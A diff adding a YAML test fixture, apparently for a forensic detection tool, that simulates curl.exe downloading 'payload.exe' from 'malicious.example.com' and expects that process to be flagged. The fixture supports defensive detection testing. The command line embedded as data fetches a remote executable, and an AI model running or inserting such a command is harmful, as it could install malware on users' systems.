@@ -1,0 +1,8 @@
+description: curl downloading external payload
+artifacts:
+  process:
+    - {pid: 3000, ppid: 1234, name: curl.exe, create_time: "2026-01-01T12:00:00Z", eprocess_addr: 30000, cmdline: "curl.exe -o C:\\Temp\\tool.exe http://malicious.example.com/payload.exe", image_path: "C:\\Windows\\System32\\curl.exe"}
+  connection:
+    - {owner_pid: 3000, protocol: "TCPv4", local_addr: "10.0.0.5", local_port: 49200, remote_addr: "203.0.113.10", remote_port: 80, state: "ESTABLISHED"}
+expect:
+  pids: [3000]
